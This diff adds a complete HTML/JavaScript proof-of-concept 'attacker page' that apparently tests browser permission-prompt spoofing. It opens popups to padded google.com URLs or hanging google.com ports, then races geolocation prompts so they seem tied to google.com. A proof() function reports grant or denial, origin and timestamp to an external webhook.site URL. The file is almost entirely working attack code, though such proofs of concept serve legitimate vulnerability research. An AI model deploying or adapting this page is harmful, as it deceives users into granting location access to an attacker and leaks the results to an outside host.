@@ -1,0 +1,94 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Permission Desync - isolated (long-url vs hanging-port)</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,system-ui;background:#f5f5f7;text-align:center;color:#111}
+h2{margin-top:40px} h3{margin:4px}
+.grp{max-width:460px;margin:18px auto;background:#fff;padding:16px;border-radius:16px;box-shadow:0 10px 40px rgba(0,0,0,.12);text-align:left}
+.a{border-top:4px solid #007aff}.b{border-top:4px solid #e63946}
+button{font-size:14px;padding:11px 14px;border-radius:10px;border:none;color:#fff;margin:5px 0;cursor:pointer;width:100%}
+.ab{background:#007aff}.bb{background:#e63946}
+small{color:#666;font-size:12px}
+#log{white-space:pre-wrap;word-break:break-all;font-family:monospace;font-size:12px;background:#111;color:#8be9fd;padding:10px;border-radius:8px;text-align:left;margin:14px}
+</style>
+</head>
+<body>
+<h2>Permission Desync &mdash; isolated tests</h2>
+<p>Attacker page: <b id="org"></b></p>
+
+<div class="grp a">
+<h3>A. LONG URL only (responsive port)</h3>
+<small>Trusted host leads, ~2KB path/hash, port 443 (responds). Pure address-bar truncation test. Does the bar show only "google.com..." and does the prompt bind to it?</small>
+<button class="ab" onclick="A1()">A1: window.open long url, prompt in opener</button>
+<button class="ab" onclick="A2()">A2: window.open long url, prompt in popup</button>
+</div>
+
+<div class="grp b">
+<h3>B. HANGING PORT only (short URL)</h3>
+<small>Short trusted URL, non-443 port that hangs (provisional nav stays). Pure port-hang test. Prompt fired during the pending window.</small>
+<button class="bb" onclick="B1(8080)">B1: hang :8080, opener prompt race</button>
+<button class="bb" onclick="B1(81)">B2: hang :81, opener prompt race</button>
+<button class="bb" onclick="B1(7000)">B3: hang :7000, opener prompt race</button>
+<button class="bb" onclick="Bpopupnav()">B4: popup then nav to hanging short url</button>
+</div>
+
+<div id="log"></div>
+
+<script>
+const WEBHOOK='https://webhook.site/a132a5ec-337f-46d5-958f-f8a8f9376120';
+var L=document.getElementById('log'); function l(m){L.textContent+=m+'\n';}
+document.getElementById('org').textContent=location.origin;
+
+var PAD='a'.repeat(1800);
+// A: long url, PORT 443 (default https, responds/redirects)
+var LONG='https://google.com/'+'login/'.repeat(40)+PAD+'#'+'google.com/'.repeat(120)+PAD;
+// B: short url, hanging ports
+function shortHang(port){ return 'https://google.com:'+port+'/'; }
+
+function proof(tag,status){
+  var p=new URLSearchParams({poc:'perm-desync-split',variant:tag,status:status,
+    origin:location.origin,ts:Date.now()});
+  new Image().src=WEBHOOK+'?'+p.toString()+'&marker=END';
+}
+function askGeo(tag,win){
+  var geo=(win||window).navigator.geolocation;
+  if(!geo){ l(tag+': no geo'); return; }
+  try{ geo.getCurrentPosition(
+    function(){ l(tag+': GRANTED'); proof(tag,'granted'); },
+    function(e){ l(tag+': '+e.message); proof(tag,'denied:'+e.code); },
+    {enableHighAccuracy:false,timeout:10000,maximumAge:0}); }
+  catch(e){ l(tag+': throw '+e.message); }
+}
+
+/* A: long url only */
+function A1(){
+  l('A1: window.open LONG (443), opener prompt');
+  var w=window.open(LONG,'_blank'); if(!w){l('  blocked');return;}
+  [60,200,500].forEach(function(ms){ setTimeout(function(){askGeo('A1',window);},ms); });
+}
+function A2(){
+  l('A2: window.open LONG (443), popup prompt');
+  var w=window.open(LONG,'_blank'); if(!w){l('  blocked');return;}
+  [200,600,1200].forEach(function(ms){ setTimeout(function(){askGeo('A2',w);},ms); });
+}
+
+/* B: hanging port only, short url */
+function B1(port){
+  l('B'+(port===8080?1:port===81?2:3)+': hang short :'+port+', opener prompt race');
+  var w=window.open(shortHang(port),'_blank'); if(!w){l('  blocked');return;}
+  [30,100,250,500].forEach(function(ms){ setTimeout(function(){askGeo('B-'+port,window);},ms); });
+  setTimeout(function(){try{w.close();}catch(e){}},4000);
+}
+function Bpopupnav(){
+  l('B4: about:blank popup then nav short hang');
+  var w=window.open('about:blank','_blank'); if(!w){l('  blocked');return;}
+  setTimeout(function(){ try{w.location.href=shortHang(8080);}catch(e){} },60);
+  [120,300,600].forEach(function(ms){ setTimeout(function(){askGeo('B4',w);},ms); });
+  setTimeout(function(){try{w.close();}catch(e){}},4000);
+}
+</script>
+</body>
+</html>
